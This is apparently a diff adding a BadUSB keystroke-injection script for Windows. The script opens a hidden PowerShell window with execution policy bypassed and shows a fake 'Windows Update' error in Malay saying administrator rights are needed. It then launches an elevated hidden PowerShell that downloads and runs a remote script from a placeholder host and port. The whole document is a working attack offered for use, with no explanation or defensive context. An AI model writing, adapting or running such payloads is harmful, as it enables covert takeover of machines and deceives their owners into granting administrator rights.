@@ -1,0 +1,10 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Add-Type -AssemblyName
+STRING  System.Windows.Forms|Out-Null;[Windows.Forms.MessageBox]::Show('Ralat konfigurasi. Pentadbir
+STRING  diperlukan.','Windows Update',0,48)|Out-Null;Start-Process powershell '-w hidden -nop -ep
+STRING  bypass -c IEX((New-Object Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))' -Verb
+STRING  RunAs"
+ENTER
